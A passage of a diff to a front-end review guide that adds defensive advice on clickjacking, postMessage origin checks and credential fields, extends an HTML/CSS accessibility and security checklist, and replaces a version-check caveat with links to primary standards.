 - **No `frame-ancestors` / `X-Frame-Options`** allows clickjacking — your page framed invisibly under a decoy. Send `frame-ancestors 'none'` unless embedding is a feature.
 - **`postMessage` without an origin check** accepts commands from any frame. Always compare `event.origin` against an allowlist before acting on `event.data`.
 - **Sensitive fields without `autocomplete` hints and a form posting over HTTP** leak credentials to the network and to the password manager. Use `autocomplete="current-password"`, HTTPS only, and never put tokens in URLs.
@@ -195,18 +402,22 @@ A common waste of time is optimising selector performance — "deep selectors ar
 2. `box-sizing: border-box` set globally; no fixed `height` on anything containing text.
 3. Semantic landmarks and real `<button>`/`<a>` elements instead of clickable `div`s; no interactive element nested inside another.
 4. Every image has `alt` and dimensions; every input has a `<label for>` or `aria-label`; ids are unique.
-5. Focus is visible and the tab order matches the visual order; `outline` is not suppressed.
-6. Contrast checked at 4.5:1 for body text; no meaning carried by colour alone.
-7. Specificity is flat and single-class; every `!important` has a comment saying why.
+5. Focus is visible and the tab order matches the visual order; `outline` is not suppressed without a `:focus-visible` replacement.
+6. Contrast checked at 4.5:1 for body text and 3:1 for large text and UI boundaries; no meaning carried by colour alone.
+7. Specificity is flat and single-class; every `!important` has a comment saying why; layer order declared once at the top.
 8. `prefers-reduced-motion` respected; animations touch only `transform` and `opacity`.
 9. No `innerHTML` with data that came from a user, a URL or an API; CSP present and not `unsafe-inline`.
 10. Fonts and images are sized, subset and lazy where appropriate — no layout shift on load.
 11. Logical properties used for anything directional, so RTL does not need a second stylesheet.
 12. Markup validates, and any validator warning that was deliberately ignored is explained in the diff.
+13. Every page works with JavaScript disabled for its content and navigation, or the failure is deliberate and documented; a print stylesheet exists where printing is likely, with `break-inside: avoid` on cards and tables.
 
 ## Primary sources and version checks
 
-These are primary documentation entry points, not a claim that every statement above is current for every release. Before relying on a version-sensitive command, API, compiler flag, runtime guarantee, or security behaviour, check the exact version used by the target project and record the version/date in the review. If an official source moves, locate its current canonical replacement rather than silently substituting a third-party summary.
-
-- [https://developer.mozilla.org/en-US/docs/Web/HTML](https://developer.mozilla.org/en-US/docs/Web/HTML)
-- [https://developer.mozilla.org/en-US/docs/Web/CSS](https://developer.mozilla.org/en-US/docs/Web/CSS)
+- [WHATWG HTML Living Standard](https://html.spec.whatwg.org/multipage/)
+- [MDN HTML reference](https://developer.mozilla.org/en-US/docs/Web/HTML)
+- [MDN CSS reference](https://developer.mozilla.org/en-US/docs/Web/CSS)
+- [CSS Cascading and Inheritance Level 5](https://drafts.csswg.org/css-cascade-5/)
+- [CSS Containment Module Level 3 — container queries](https://drafts.csswg.org/css-contain-3/)
+- [W3C WCAG 2.2 Recommendation](https://www.w3.org/TR/WCAG22/)
+- [web-platform-dx Baseline status](https://web-platform-dx.github.io/web-features/)
